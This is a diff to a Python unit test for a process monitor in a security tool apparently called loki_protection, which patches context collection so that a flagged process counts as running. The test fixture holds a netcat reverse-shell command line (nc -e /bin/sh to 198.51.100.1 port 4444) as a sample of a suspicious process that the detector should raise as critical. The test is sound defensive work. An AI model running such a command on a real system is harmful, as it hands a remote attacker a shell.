@@ -5,6 +5,7 @@ from unittest.mock import MagicMock, patch
 
 import psutil
 
+from loki_protection.process_context import ProcessContext
 from loki_protection.process_monitor import ProcessMonitor
 
 
@@ -144,8 +145,10 @@ class ProcessMonitorTest(unittest.TestCase):
         with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
             monitor._scan()
         procs = [_proc(400, "nc", 0, cmdline=["/bin/nc", "-e", "/bin/sh", "198.51.100.1", "4444"])]
+        # 終了済みのプロセスには kill を勧めないため、動作中（調べられる）ものとして検知させる
         with patch("loki_protection.process_monitor.psutil.process_iter", return_value=procs):
-            monitor._scan()
+            with patch("loki_protection.process_monitor.collect_context", return_value=ProcessContext(running=True)):
+                monitor._scan()
 
         self.assertEqual(alert_manager.alert.call_count, 2)  # info(全記録) + critical(不審)
         severities = [c.kwargs["severity"] for c in alert_manager.alert.call_args_list]
